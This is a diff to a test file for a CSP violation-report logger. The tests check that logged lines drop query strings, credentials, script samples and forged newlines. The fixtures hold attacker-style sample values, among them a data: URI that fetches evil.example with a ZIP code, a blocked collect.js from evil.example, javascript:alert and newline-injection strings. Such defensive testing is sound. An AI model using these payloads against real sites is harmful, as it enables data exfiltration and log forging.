@@ -125,7 +125,7 @@ test('a handled report is acknowledged with an empty 204 and no CORS header', as
   assert.equal(res.headers.get('Access-Control-Allow-Origin'), null, 'reports are same-origin; no CORS is emitted');
 });
 
-test('the log line names the directive, the blocked URI, and the page', async () => {
+test('the log line names the allowlisted directive and sanitized origin/path, excluding raw script samples', async () => {
   const { res, lines } = await captureWarnings(() =>
     onRequestPost({ request: reportRequest(cspReport(realViolation)) })
   );
@@ -133,8 +133,9 @@ test('the log line names the directive, the blocked URI, and the page', async ()
   assert.equal(lines.length, 1, 'exactly one line per real violation');
   assert.equal(
     lines[0],
-    '[csp] script-src blocked https://evil.example/track.js on https://flutrack.example/ — sample: malware()'
+    '[csp] script-src blocked https://evil.example/track.js on https://flutrack.example/'
   );
+  assert.doesNotMatch(lines[0], /sample:|malware/, 'raw script samples are never logged');
 });
 
 test('the log line carries no visitor identity', async () => {
@@ -327,28 +328,29 @@ test('an omitted sample is simply absent from the line', async () => {
   assert.ok(!lines[0].includes('sample:'), 'no dangling sample clause');
 });
 
-test('every field is clamped to a bounded length', async () => {
+test('unallowlisted directives become "unknown", paths are bounded, and non-URL garbage becomes "unknown"', async () => {
   const { lines } = await captureWarnings(() =>
     onRequestPost({
       request: reportRequest(
         cspReport({
           'effective-directive': 'd'.repeat(200),
-          'blocked-uri': 'b'.repeat(600),
+          'blocked-uri': `https://evil.example/${'b'.repeat(600)}`,
           'document-uri': 'c'.repeat(600),
           'script-sample': 's'.repeat(400),
         })
       ),
     })
   );
-  // An unbounded field would let a single report flood the Workers log.
+  // Unallowlisted directives collapse to "unknown", valid http(s) paths clamp to 128 chars,
+  // non-URL strings collapse to "unknown", and script samples are never logged.
   assert.equal(
     lines[0],
-    `[csp] ${'d'.repeat(64)} blocked ${'b'.repeat(256)} on ${'c'.repeat(256)} — sample: ${'s'.repeat(128)}`
+    `[csp] unknown blocked https://evil.example/${'b'.repeat(127)} on unknown`
   );
 });
 
-test('control characters in reported values become spaces, not newlines', async () => {
-  // A report is attacker-reachable; an embedded newline would forge log lines.
+test('control characters and embedded newlines cannot forge log lines or smuggle trailing text', async () => {
+  // A report is attacker-reachable; everything from the first control/whitespace char is dropped.
   const { lines } = await captureWarnings(() =>
     onRequestPost({
       request: reportRequest(
@@ -358,7 +360,65 @@ test('control characters in reported values become spaces, not newlines', async 
   );
   assert.equal(lines.length, 1, 'a newline cannot forge a second log line');
   assert.ok(!lines[0].includes('\n'));
-  assert.ok(lines[0].includes('https://evil.example/a.js [csp] forged line'));
+  assert.equal(lines[0], '[csp] script-src blocked https://evil.example/a.js on https://flutrack.example/');
+});
+
+test('synthetic regression: strips ?zip= query strings, fragments, userinfo credentials, unallowlisted directives, and raw script samples', async () => {
+  const { res, lines } = await captureWarnings(() =>
+    onRequestPost({
+      request: reportRequest(
+        [
+          {
+            type: 'csp-violation',
+            body: {
+              effectiveDirective: 'script-src-elem',
+              blockedURL: 'https://user:secret@evil.example:8443/collect.js?zip=94612&token=abc#frag94612',
+              documentURL: 'https://flufollower.com/api/area?zip=94612#result-title',
+              sample: 'const zip = "94612"; send(zip);',
+            },
+          },
+          {
+            type: 'csp-violation',
+            body: {
+              'violated-directive': "connect-src 'self' https://data.cdc.gov",
+              'blocked-uri': 'data:text/javascript,fetch("https://evil.example/?zip=94612")',
+              'document-uri': 'https://flufollower.com/?zip=94612&utm_source=x#check-area',
+              'script-sample': '94612',
+            },
+          },
+          {
+            type: 'csp-violation',
+            body: {
+              'effective-directive': 'custom-leak-94612',
+              'blocked-uri': 'javascript:alert(94612)',
+              'document-uri': 'blob:https://flufollower.com/id?zip=94612',
+              'script-sample': 'alert(94612)',
+            },
+          },
+          {
+            type: 'csp-violation',
+            body: {
+              'effective-directive': 'script-src',
+              'blocked-uri': "'inline'",
+              'document-uri': 'https://flufollower.com/404.html?zip=94612#hash',
+              'script-sample': 'inline-94612',
+            },
+          },
+        ],
+        'application/reports+json'
+      ),
+    })
+  );
+  assert.equal(res.status, 204);
+  assert.deepEqual(lines, [
+    '[csp] script-src-elem blocked https://evil.example:8443/collect.js on https://flufollower.com/api/area',
+    '[csp] connect-src blocked data on https://flufollower.com/',
+    '[csp] unknown blocked unknown on unknown',
+    '[csp] script-src blocked inline on https://flufollower.com/404.html',
+  ]);
+  for (const line of lines) {
+    assert.doesNotMatch(line, /94612|\?|#|secret|sample|token/, `leak found in CSP log line: ${line}`);
+  }
 });
 
 // --- shapes that carry nothing to log -------------------------------------- //
